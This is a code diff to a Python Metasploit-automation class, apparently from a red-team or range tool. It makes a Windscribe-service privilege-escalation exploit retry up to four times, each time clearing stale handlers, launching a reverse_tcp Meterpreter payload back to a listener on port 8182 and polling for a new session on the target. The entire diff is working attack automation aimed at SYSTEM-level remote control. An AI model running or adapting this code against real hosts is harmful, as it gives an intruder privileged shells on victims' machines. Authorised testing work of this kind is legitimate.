@@ -234,22 +234,35 @@ class MsfModuleMixin:
 
         sessions_before = set(self.get_sessions().keys())
 
-        self.run_module(
-                        module_type = 'exploit',
-                        module_name = 'windows/local/windscribe_windscribeservice_priv_esc',
-                        module_params = {'SESSION': session_id},
-                        payload_name = 'windows/meterpreter/reverse_tcp',
-                        payload_params = {'LHOST': self.lhost, 'LPORT': 8182},
-                )
+        # The named-pipe exploit is flaky: a single run lands a session only about
+        # half the time (the service does not always launch the payload), so run
+        # it a few times. Clear any stale reverse handler between tries so the
+        # payload's LPORT 8182 stays free to bind.
+        for attempt in range(4):
+            for jid in list(self.client.jobs.list.keys()):
+                try:
+                    self.client.jobs.stop(jid)
+                except Exception:
+                    pass
 
-        for _ in range(18):
-            time.sleep(5)
-            new_sessions = set(self.get_sessions().keys()) - sessions_before
-            on_host = [s for s in new_sessions
-                       if self.get_sessions()[s].get('session_host') == rhost
-                       or self.get_sessions()[s].get('target_host') == rhost]
-            if on_host:
-                return str(sorted(on_host, key=int)[-1])
+            self.run_module(
+                            module_type = 'exploit',
+                            module_name = 'windows/local/windscribe_windscribeservice_priv_esc',
+                            module_params = {'SESSION': session_id},
+                            payload_name = 'windows/meterpreter/reverse_tcp',
+                            payload_params = {'LHOST': self.lhost, 'LPORT': 8182},
+                    )
+
+            for _ in range(12):
+                time.sleep(5)
+                new_sessions = set(self.get_sessions().keys()) - sessions_before
+                on_host = [s for s in new_sessions
+                           if self.get_sessions()[s].get('session_host') == rhost
+                           or self.get_sessions()[s].get('target_host') == rhost]
+                if on_host:
+                    return str(sorted(on_host, key=int)[-1])
+            self.logger.info('pe_windscribe produced no session (attempt %d/4); retrying', attempt + 1)
+
         return None
 
     def post_shell_to_meterpreter(self, session_id: Any) -> str | None:
